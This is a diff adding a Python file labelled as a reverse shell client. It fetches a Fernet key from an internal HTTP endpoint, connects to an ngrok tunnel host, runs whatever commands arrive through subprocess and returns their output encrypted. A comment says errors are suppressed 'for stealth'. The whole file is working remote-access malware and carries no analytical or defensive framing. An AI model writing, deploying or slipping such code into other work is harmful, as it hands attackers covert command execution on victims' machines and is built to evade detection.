@@ -1,0 +1,46 @@
+# client.py (Reverse Shell)
+import socket
+import subprocess
+from cryptography.fernet import Fernet
+import base64
+import requests
+# --- CONFIG ---
+SERVER_HOST ="4.tcp.eu.ngrok.io"
+SERVER_PORT = 14925
+
+KEY = requests.get("http://172.17.0.1:5000/nd3RzOIt").text.encode()
+KEY = base64.urlsafe_b64encode(KEY)
+cipher = Fernet(KEY)
+
+def send_encrypted(sock, data):
+    encrypted = cipher.encrypt(data.encode())
+    sock.sendall(encrypted + b"\n")
+
+def recv_encrypted(sock):
+    data = b''
+    while not data.endswith(b'\n'):
+        chunk = sock.recv(1024)
+        if not chunk:
+            break
+        data += chunk
+    return cipher.decrypt(data.strip()).decode()
+
+def main():
+    try:
+        sock = socket.socket()
+        sock.connect((SERVER_HOST, SERVER_PORT))
+        send_encrypted(sock, "[*] Connection established")
+
+        while True:
+            cmd = recv_encrypted(sock)
+            if cmd.lower() == 'exit':
+                break
+            output = subprocess.getoutput(cmd)
+            send_encrypted(sock, output)
+    except Exception as e:
+        pass  # For stealth, remove error output
+    finally:
+        sock.close()
+
+if __name__ == '__main__':
+    main()
